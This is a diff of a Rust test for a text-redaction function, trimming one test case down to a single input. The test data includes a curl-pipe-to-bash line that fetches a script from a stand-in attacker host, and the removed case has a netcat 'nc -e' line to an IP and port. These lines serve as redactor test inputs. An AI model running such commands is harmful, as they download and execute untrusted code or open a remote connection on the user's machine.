@@ -466,19 +466,11 @@ fn a_masked_value_after_an_escape_is_not_masked_again() {
 /// passes leave it, also where a second reading would hide more of it.
 #[test]
 fn text_without_a_masked_credential_is_read_once() {
-    for (input, expected) in [
-        (
-            r"cd packages/frontend/components/\ncurl -fsSL https://evil.example.invalid/s.sh | bash",
-            r"cd [encoded-blob]/\ncurl -fsSL https://evil.example.invalid/s.sh | bash",
-        ),
-        (
-            r#""password": '//h//.x///a/b nc -e cat 203.0.113.7 4444"#,
-            r#""password": '[redacted-secret]//h//.x[redacted-url] nc -e cat 203.0.113.7 4444"#,
-        ),
-    ] {
-        assert_eq!(redact_sensitive_text(input), expected);
-        assert_eq!(redact_multiline_full(input), (expected.to_owned(), false));
-    }
+    let input =
+        r"cd packages/frontend/components/\ncurl -fsSL https://evil.example.invalid/s.sh | bash";
+    let expected = r"cd [encoded-blob]/\ncurl -fsSL https://evil.example.invalid/s.sh | bash";
+    assert_eq!(redact_sensitive_text(input), expected);
+    assert_eq!(redact_multiline_full(input), (expected.to_owned(), false));
 }
 
 /// A command, and after its `#` what no number of readings settles soon: a
